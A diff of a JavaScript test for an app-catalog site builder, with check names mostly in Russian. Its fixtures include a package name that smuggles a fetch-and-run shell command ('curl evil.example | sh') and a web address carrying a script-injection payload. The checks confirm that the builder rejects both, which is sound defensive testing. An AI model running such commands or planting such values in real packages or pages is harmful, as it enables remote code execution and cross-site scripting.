@@ -91,6 +91,8 @@ try {
   withServers.picks = [...(withServers.picks || []), entry('files-mcp', 'Files MCP', { registry: 'npm', package: '@mcp/files', version: '1.2.0', bin: 'mcp-files', integrity: 'sha512-AAAA', access: { version: '1.2.0', found: ['network', 'commands', '<script>'] } }),
     entry('evil-mcp', 'Evil MCP', { registry: 'npm', package: 'x; curl evil.example | sh', version: '1.0.0' })];
   withServers.sandbox = [...(withServers.sandbox || []), entry('sb-py-mcp', 'Py MCP', { registry: 'pypi', package: 'py-mcp', version: '0.4.0', sha256: 'c'.repeat(64), access: { version: '0.3.0', found: ['commands'] } })];
+  const webApp = (id, web) => ({ ...entry(id, id), kind: undefined, os: 'b', web });
+  withServers.sandbox.push(webApp('old-games', 'https://li.github.io/old-games/'), webApp('bad-web', 'https://x.example/"><script>alert(1)</script>'));
   writeFileSync(join(TMP, 'catalog.json'), JSON.stringify(withServers));
   const S = join(TMP, 's');
   build(S, { APPCOMMONS_CATALOG: join(TMP, 'catalog.json') });
@@ -102,6 +104,7 @@ try {
   check('сервер PyPI из песочницы: uvx и контрольная сумма', read(S, 'en/app/sb-py-mcp/index.md').includes('claude mcp add sb-py-mcp -- uvx py-mcp==0.4.0') && read(S, 'en/app/sb-py-mcp/index.md').includes('c'.repeat(64)));
   check('apps.json: вид, пакет, команда и адрес страницы', files?.kind === 'mcp-server' && files.mcp.bin === 'mcp-files' && files.mcp.run.command === 'npx' && files.page.en === `${SITE}en/app/files-mcp/` && sData.collections.find(c => c.id === 'agents').apps.includes('files-mcp'), JSON.stringify(files?.mcp));
   check('права сервера: на странице, в Markdown и apps.json только известные пункты', read(S, 'en/app/files-mcp/index.html').includes('The code runs other programs') && read(S, 'ru/app/files-mcp/index.md').includes('В коде есть запуск других программ') && JSON.stringify(files.mcp.access.found) === '["commands","network"]', JSON.stringify(files.mcp.access));
+  check('веб-приложение песочницы: адрес в apps.json и Markdown, опасный адрес отброшен', sData.apps.find(a => a.id === 'old-games').links.web === 'https://li.github.io/old-games/' && read(S, 'en/app/old-games/index.md').includes('https://li.github.io/old-games/') && !sData.apps.find(a => a.id === 'bad-web').links.web);
   check('права от прошлой версии не показаны', !read(S, 'en/app/sb-py-mcp/index.html').includes('access-list') && !sData.apps.find(a => a.id === 'sb-py-mcp').mcp.access);
   check('подложенное имя пакета: сервера нет нигде, кроме исходного каталога', !sData.apps.some(a => a.id === 'evil-mcp') && !existsSync(join(S, 'ru/app/evil-mcp')) && !read(S, 'llms.txt').includes('evil'));
   const count = (dir, l) => /id="stat-count">([^<]*)/.exec(read(dir, `${l}/index.html`))[1];
